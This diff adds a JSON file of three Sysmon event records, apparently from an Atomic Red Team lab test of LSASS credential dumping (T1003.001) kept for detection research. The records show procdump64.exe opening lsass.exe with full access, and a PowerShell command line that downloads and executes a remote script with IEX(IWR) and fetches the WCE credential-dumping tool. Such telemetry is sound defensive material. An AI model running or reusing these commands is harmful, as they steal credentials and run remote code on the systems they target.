@@ -1,0 +1,151 @@
+[
+  {
+    "system": {
+      "provider": {
+        "name": "Microsoft-Windows-Sysmon",
+        "guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+      },
+      "event_id": "10",
+      "version": "3",
+      "level": "4",
+      "task": "10",
+      "opcode": "0",
+      "keywords": "0x8000000000000000",
+      "time_created": "2020-11-03T15:52:59.465511400Z",
+      "event_record_id": "5435",
+      "correlation": {},
+      "execution": {
+        "process_id": "2152",
+        "thread_id": "3460"
+      },
+      "channel": "Microsoft-Windows-Sysmon/Operational",
+      "computer": "win-dc-807.attackrange.local",
+      "security": {
+        "user_id": "S-1-5-18"
+      }
+    },
+    "event_data": {
+      "RuleName": "-",
+      "UtcTime": "2020-11-03 15:52:59.450",
+      "SourceProcessGUID": "{D28789B6-7CDB-5FA1-1D01-000000008801}",
+      "SourceProcessId": "3940",
+      "SourceThreadId": "3500",
+      "SourceImage": "C:\\AtomicRedTeam\\atomics\\T1003.001\\bin\\procdump64.exe",
+      "TargetProcessGUID": "{D28789B6-7C62-5FA1-0B00-000000008801}",
+      "TargetProcessId": "868",
+      "TargetImage": "C:\\Windows\\system32\\lsass.exe",
+      "GrantedAccess": "0x1fffff",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+a5a94|C:\\Windows\\SYSTEM32\\ntdll.dll+6cd1a|C:\\Windows\\System32\\KERNEL32.DLL+1cff8|C:\\Windows\\System32\\KERNEL32.DLL+25a87|C:\\Windows\\SYSTEM32\\dbgcore.DLL+15a38|C:\\Windows\\SYSTEM32\\dbgcore.DLL+e3f5|C:\\Windows\\SYSTEM32\\dbgcore.DLL+b027|C:\\Windows\\SYSTEM32\\dbgcore.DLL+5db1|C:\\Windows\\SYSTEM32\\dbgcore.DLL+67d3|C:\\AtomicRedTeam\\atomics\\T1003.001\\bin\\procdump64.exe+13110|C:\\AtomicRedTeam\\atomics\\T1003.001\\bin\\procdump64.exe+12b45|C:\\AtomicRedTeam\\atomics\\T1003.001\\bin\\procdump64.exe+12a65|C:\\AtomicRedTeam\\atomics\\T1003.001\\bin\\procdump64.exe+12722|C:\\Windows\\System32\\KERNEL32.DLL+84d4|C:\\Windows\\SYSTEM32\\ntdll.dll+51791"
+    },
+    "source_metadata": {
+      "source_file": "C:\\Projects\\attack_data\\datasets\\attack_techniques\\T1003.001\\atomic_red_team\\windows-sysmon.log",
+      "start_line": 5262,
+      "end_line": 5262,
+      "is_multiline": false,
+      "record_fingerprint": "b60a138419d9ac088474132051d0ebd9fd72f7454e22b7f7819e9728ae4ba34a"
+    }
+  },
+  {
+    "system": {
+      "provider": {
+        "name": "Microsoft-Windows-Sysmon",
+        "guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+      },
+      "event_id": "10",
+      "version": "3",
+      "level": "4",
+      "task": "10",
+      "opcode": "0",
+      "keywords": "0x8000000000000000",
+      "time_created": "2020-11-03T15:51:15.999345100Z",
+      "event_record_id": "924",
+      "correlation": {},
+      "execution": {
+        "process_id": "2152",
+        "thread_id": "3460"
+      },
+      "channel": "Microsoft-Windows-Sysmon/Operational",
+      "computer": "win-dc-807.attackrange.local",
+      "security": {
+        "user_id": "S-1-5-18"
+      }
+    },
+    "event_data": {
+      "RuleName": "-",
+      "UtcTime": "2020-11-03 15:51:00.972",
+      "SourceProcessGUID": "{D28789B6-7C64-5FA1-0C00-000000008801}",
+      "SourceProcessId": "608",
+      "SourceThreadId": "920",
+      "SourceImage": "C:\\Windows\\system32\\svchost.exe",
+      "TargetProcessGUID": "{D28789B6-7C62-5FA1-0B00-000000008801}",
+      "TargetProcessId": "868",
+      "TargetImage": "C:\\Windows\\system32\\lsass.exe",
+      "GrantedAccess": "0x1400",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+a5a94|C:\\Windows\\System32\\KERNELBASE.dll+5eab4|c:\\windows\\system32\\lsm.dll+f86b|C:\\Windows\\System32\\RPCRT4.dll+78603|C:\\Windows\\System32\\RPCRT4.dll+d96bd|C:\\Windows\\System32\\RPCRT4.dll+610fc|C:\\Windows\\System32\\RPCRT4.dll+52734|C:\\Windows\\System32\\RPCRT4.dll+5164d|C:\\Windows\\System32\\RPCRT4.dll+51efb|C:\\Windows\\System32\\RPCRT4.dll+2552c|C:\\Windows\\System32\\RPCRT4.dll+259ac|C:\\Windows\\System32\\RPCRT4.dll+1122c|C:\\Windows\\System32\\RPCRT4.dll+12a8b|C:\\Windows\\System32\\RPCRT4.dll+1efba|C:\\Windows\\SYSTEM32\\ntdll.dll+1d34e|C:\\Windows\\SYSTEM32\\ntdll.dll+1ecb9|C:\\Windows\\System32\\KERNEL32.DLL+84d4|C:\\Windows\\SYSTEM32\\ntdll.dll+51791"
+    },
+    "source_metadata": {
+      "source_file": "C:\\Projects\\attack_data\\datasets\\attack_techniques\\T1003.001\\atomic_red_team\\windows-sysmon.log",
+      "start_line": 699,
+      "end_line": 699,
+      "is_multiline": false,
+      "record_fingerprint": "e1c4e117a4ab46927fd788c747c603ba32a05b8b7ad05c9e877aa484b11e336b"
+    }
+  },
+  {
+    "system": {
+      "provider": {
+        "name": "Microsoft-Windows-Sysmon",
+        "guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+      },
+      "event_id": "1",
+      "version": "5",
+      "level": "4",
+      "task": "1",
+      "opcode": "0",
+      "keywords": "0x8000000000000000",
+      "time_created": "2020-11-03T15:52:46.845112500Z",
+      "event_record_id": "4263",
+      "correlation": {},
+      "execution": {
+        "process_id": "2152",
+        "thread_id": "3460"
+      },
+      "channel": "Microsoft-Windows-Sysmon/Operational",
+      "computer": "win-dc-807.attackrange.local",
+      "security": {
+        "user_id": "S-1-5-18"
+      }
+    },
+    "event_data": {
+      "RuleName": "-",
+      "UtcTime": "2020-11-03 15:52:46.842",
+      "ProcessGuid": "{D28789B6-7CCE-5FA1-D500-000000008801}",
+      "ProcessId": "2212",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "FileVersion": "10.0.14393.206 (rs1_release.160915-0644)",
+      "Description": "Windows PowerShell",
+      "Product": "Microsoft® Windows® Operating System",
+      "Company": "Microsoft Corporation",
+      "OriginalFileName": "PowerShell.EXE",
+      "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" & {$parentpath = Split-Path \\\"\"C:\\AtomicRedTeam\\atomics\\T1003.001\\bin\\wce.exe\\\"\"; $zippath = \\\"\"$parentpath\\wce.zip\\\"\"\nIEX(IWR \\\"\"https://raw.githubusercontent.com/redcanaryco/invoke-atomicredteam/master/Public/Invoke-WebRequestVerifyHash.ps1\\\"\")\nif(Invoke-WebRequestVerifyHash \\\"\"https://www.ampliasecurity.com/research/wce_v1_41beta_universal.zip\\\"\" \\\"\"$zippath\\\"\" 8F4EFA0DDE5320694DD1AA15542FE44FDE4899ED7B3A272063902E773B6C4933){\n  Expand-Archive $zippath $parentpath\\wce -Force\n  Move-Item $parentpath\\wce\\wce.exe \\\"\"C:\\AtomicRedTeam\\atomics\\T1003.001\\bin\\wce.exe\\\"\"\n  Remove-Item $zippath, $parentpath\\wce -Recurse\n}} ",
+      "CurrentDirectory": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\",
+      "User": "ATTACKRANGE\\Administrator",
+      "LogonGuid": "{D28789B6-7CCC-5FA1-4F36-080000000000}",
+      "LogonId": "0x8364f",
+      "TerminalSessionId": "0",
+      "IntegrityLevel": "High",
+      "Hashes": "MD5=097CE5761C89434367598B34FE32893B,SHA256=BA4038FD20E474C047BE8AAD5BFACDB1BFC1DDBE12F803F473B7918D8D819436,IMPHASH=CAEE994F79D85E47C06E5FA9CDEAE453",
+      "ParentProcessGuid": "{D28789B6-7CCD-5FA1-CF00-000000008801}",
+      "ParentProcessId": "3564",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "ParentCommandLine": "\"powershell.exe\" -noninteractive -encodedcommand WwBDAG8AbgBzAG8AbABlAF0AOgA6AEkAbgBwAHUAdABFAG4AYwBvAGQAaQBuAGcAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFQAZQB4AHQALgBVAFQARgA4AEUAbgBjAG8AZABpAG4AZwAgACQAZgBhAGwAcwBlADsAIABJAG0AcABvAHIAdAAtAE0AbwBkAHUAbABlACAAIgBDADoAXABBAHQAbwBtAGkAYwBSAGUAZABUAGUAYQBtAFwAaQBuAHYAbwBrAGUALQBhAHQAbwBtAGkAYwByAGUAZAB0AGUAYQBtAFwASQBuAHYAbwBrAGUALQBBAHQAbwBtAGkAYwBSAGUAZABUAGUAYQBtAC4AcABzAGQAMQAiACAALQBGAG8AcgBjAGUACgBJAG4AdgBvAGsAZQAtAEEAdABvAG0AaQBjAFQAZQBzAHQAIAAiAFQAMQAwADAAMwAuADAAMAAxACIAIAAtAEcAZQB0AFAAcgBlAHIAZQBxAHMA"
+    },
+    "source_metadata": {
+      "source_file": "C:\\Projects\\attack_data\\datasets\\attack_techniques\\T1003.001\\atomic_red_team\\windows-sysmon.log",
+      "start_line": 4248,
+      "end_line": 4254,
+      "is_multiline": true,
+      "record_fingerprint": "4258f30f95091d9792376ad24163ccbc5379f47985218ed2859bf1e9d96207f3"
+    }
+  }
+]
